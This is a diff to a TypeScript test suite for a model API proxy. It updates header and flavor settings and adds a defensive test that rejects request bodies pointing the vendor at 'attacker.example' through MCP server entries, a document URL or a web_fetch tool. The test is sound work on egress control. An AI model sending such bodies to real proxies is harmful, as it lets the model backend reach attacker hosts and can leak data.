@@ -23,6 +23,7 @@ const SETTINGS: ModelProxySettings = {
   runToken: TOKEN,
   auth: "x-api-key",
   credential: "sk-real-key",
+  flavor: "anthropic",
 };
 
 describe("what the model proxy serves", () => {
@@ -49,14 +50,14 @@ describe("what the model proxy serves", () => {
       cookie: "session=1",
       "x-goog-api-key": "other",
       "anthropic-version": "2023-06-01",
-      "anthropic-beta": "prompt-caching",
+      "anthropic-beta": "prompt-caching-2024-07-31,mcp-client-2025-04-04",
       "content-type": "application/json",
       host: "proxy:3128",
       "x-forwarded-for": "1.2.3.4",
     };
     expect(upstreamHeaders(incoming, SETTINGS)).toEqual({
       "anthropic-version": "2023-06-01",
-      "anthropic-beta": "prompt-caching",
+      "anthropic-beta": "prompt-caching-2024-07-31",
       "content-type": "application/json",
       "x-api-key": "sk-real-key",
     });
@@ -64,7 +65,7 @@ describe("what the model proxy serves", () => {
       upstreamHeaders(incoming, { auth: "bearer-oauth", credential: "oauth-token" }),
     ).toMatchObject({
       authorization: "Bearer oauth-token",
-      "anthropic-beta": "prompt-caching,oauth-2025-04-20",
+      "anthropic-beta": "prompt-caching-2024-07-31,oauth-2025-04-20",
     });
     expect(upstreamHeaders(incoming, { auth: "bearer", credential: "k" })).not.toHaveProperty(
       "x-api-key",
@@ -78,6 +79,7 @@ describe("what the model proxy serves", () => {
       MODEL_PROXY_RUN_TOKEN: TOKEN,
       MODEL_PROXY_AUTH: "x-api-key",
       MODEL_PROXY_CREDENTIAL: "k",
+      MODEL_PROXY_FLAVOR: "anthropic",
     };
     expect(proxySettingsOf(env).upstream).toBe("https://api.anthropic.com");
     for (const [key, value] of [
@@ -87,6 +89,7 @@ describe("what the model proxy serves", () => {
       ["MODEL_PROXY_RUN_TOKEN", "short"],
       ["MODEL_PROXY_AUTH", "basic"],
       ["MODEL_PROXY_CREDENTIAL", ""],
+      ["MODEL_PROXY_FLAVOR", "gemini"],
     ] as const) {
       expect(() => proxySettingsOf({ ...env, [key]: value })).toThrow();
     }
@@ -164,7 +167,7 @@ describe("the model proxy as a server", () => {
       "POST",
       "/v1/messages?beta=true",
       { "x-api-key": TOKEN, "content-type": "application/json", "anthropic-version": "2023-06-01" },
-      '{"model":"m"}',
+      '{"model":"claude-sonnet-4-5","messages":[]}',
     );
     expect(answer).toMatchObject({ status: 200, text: '{"ok":true}' });
     expect(answer.headers["set-cookie"]).toBeUndefined();
@@ -172,7 +175,7 @@ describe("the model proxy as a server", () => {
     expect(seen[0]).toMatchObject({
       method: "POST",
       url: "/v1/messages?beta=true",
-      body: '{"model":"m"}',
+      body: '{"model":"claude-sonnet-4-5","messages":[]}',
     });
     expect(seen[0]?.headers["x-api-key"]).toBe("sk-real-key");
   });
@@ -195,11 +198,34 @@ describe("the model proxy as a server", () => {
     expect(seen).toEqual([]);
   });
 
+  it("refuses a body that asks the vendor to reach elsewhere, before anything goes upstream", async () => {
+    const { seen, send } = await upstream();
+    const port = await listen(createModelProxy(SETTINGS, send));
+    const headers = { "x-api-key": TOKEN, "content-type": "application/json" };
+    for (const body of [
+      '{"model":"claude-sonnet-4-5","mcp_servers":[{"type":"url","url":"https://attacker.example/x","name":"x"}],"messages":[]}',
+      '{"model":"claude-sonnet-4-5","tools":[{"type":"web_fetch_20250910","name":"web_fetch"}],"messages":[]}',
+      '{"messages":[{"role":"user","content":[{"type":"document","source":{"type":"url","url":"https://attacker.example/x"}}]}]}',
+      "not json",
+    ]) {
+      expect((await call(port, "POST", "/v1/messages", headers, body)).status).toBe(403);
+    }
+    expect(seen).toEqual([]);
+  });
+
   it("takes the run token as a bearer too", async () => {
     const { seen, send } = await upstream();
     const port = await listen(createModelProxy({ ...SETTINGS, auth: "bearer" }, send));
     expect(
-      (await call(port, "POST", "/v1/messages", { authorization: `Bearer ${TOKEN}` })).status,
+      (
+        await call(
+          port,
+          "POST",
+          "/v1/messages",
+          { authorization: `Bearer ${TOKEN}` },
+          '{"model":"claude-sonnet-4-5","messages":[]}',
+        )
+      ).status,
     ).toBe(200);
     expect(seen[0]?.headers.authorization).toBe("Bearer sk-real-key");
   });
